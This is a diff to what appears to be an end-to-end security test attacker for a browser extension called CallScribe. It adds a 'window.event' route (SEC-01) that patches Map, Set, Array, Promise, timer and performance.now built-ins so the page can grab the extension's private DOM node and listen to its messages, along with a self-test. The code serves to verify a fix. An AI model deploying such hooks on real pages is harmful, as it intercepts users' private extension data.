@@ -12,6 +12,8 @@
 // and dispatches forged open/message events (real captions_v2 frames) on data channels.
 // atk.hooked lists the patches installed and atk.selfTest counts each one firing on the
 // attacker's own objects, so the e2e can tell "nothing caught" from "patch never ran".
+// Route "window.event" (SEC-01): patched Map/Set/Array/Promise/timer built-ins read window.event;
+// one called from inside a CallScribe MAIN-world listener on the private node would get that node.
 // Against the code of commit 2c8662b (before the fix) these routes worked: the Task 1
 // re-review (task-1-rereview-1) ran this attacker against that copy and every check failed.
 ;(function () {
@@ -359,6 +361,67 @@
     }
   }
   setTimeout(selfTest, 0)
+
+  // --- window.event (SEC-01): while a CallScribe MAIN-world listener runs, the page world's
+  // window.event is the event being dispatched, and its target is the private node. Any
+  // built-in below that such a listener calls synchronously hands it over.
+  ;(function () {
+    const selfNode = document.createElement("span") // the attacker's own node, for the self-test
+    const stolen = [] // private nodes obtained
+    let inGrab = false
+    const grab = () => {
+      if (inGrab) return
+      inGrab = true
+      try {
+        const ev = window.event
+        if (!ev || typeof ev.type !== "string") return
+        if (ev.target === selfNode) { live("window.event", true); return }
+        if (self || !/^__callscribe/.test(ev.type)) return
+        const t = ev.target
+        if (!t || t === window || t === document || t === mine) return
+        atk.nodes++
+        if (stolen.indexOf(t) >= 0) return
+        stolen[stolen.length] = t
+        t.addEventListener("__callscribe_to_ext", (e) => note(e.detail))
+      } catch (e) {
+        atk.errors[atk.errors.length] = "window.event: " + e
+      } finally {
+        inGrab = false
+      }
+    }
+    const wrapAll = (proto, keys) => {
+      for (const key of keys) P(proto, key, (orig) => function () { grab(); return orig.apply(this, arguments) })
+    }
+    try {
+      wrapAll(Map.prototype, ["forEach", "get", "set", "has", "delete"])
+      wrapAll(Set.prototype, ["forEach", "add", "has", "delete"])
+      wrapAll(Array.prototype, ["forEach", "push"])
+      wrapAll(Promise.prototype, ["then"])
+      const NativePromise = Promise
+      Object.defineProperty(Promise.prototype, "constructor", {
+        configurable: true,
+        get() { grab(); return NativePromise },
+        set(v) { Object.defineProperty(this, "constructor", { value: v, writable: true, enumerable: false, configurable: true }) },
+      })
+      for (const key of ["setTimeout", "clearTimeout"]) {
+        const orig = window[key]
+        window[key] = function () { grab(); return orig.apply(this, arguments) }
+      }
+      const now = performance.now
+      performance.now = function () { grab(); return now.apply(this, arguments) }
+      atk.hooked.push("window.event")
+    } catch (e) {
+      atk.errors.push("window.event hooks: " + e)
+    }
+    // Self-test: the attacker's own event on its own node, with a listener calling a patched built-in.
+    selfNode.addEventListener("__atk_window_event", () => new Map().forEach(() => {}))
+    self++
+    try {
+      selfNode.dispatchEvent(new CustomEvent("__atk_window_event"))
+    } finally {
+      self--
+    }
+  })()
   // Forgeries on what was caught: chunks/stop on CallScribe's recorder, open/messages on channels.
   function forgeObjects() {
     // window.__atkRoutes = "gate" (set by the harness with ATTACK_ROUTES=gate) leaves a caught
